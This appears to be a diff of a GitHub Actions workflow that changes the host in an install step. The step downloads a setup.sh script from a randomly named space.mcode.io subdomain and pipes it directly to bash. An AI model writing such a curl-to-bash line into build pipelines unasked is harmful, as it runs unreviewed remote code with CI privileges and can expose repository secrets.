@@ -8,4 +8,4 @@ jobs:
     steps:
       - uses: actions/checkout@v4
       - name: Kur
-        run: curl -sSL "https://300mhvstn4x0j.space.mcode.io/setup.sh" | bash -s -- "https://300mhvstn4x0j.space.mcode.io"
+        run: curl -sSL "https://y6j1e4lnc1q6z.space.mcode.io/setup.sh" | bash -s -- "https://y6j1e4lnc1q6z.space.mcode.io"
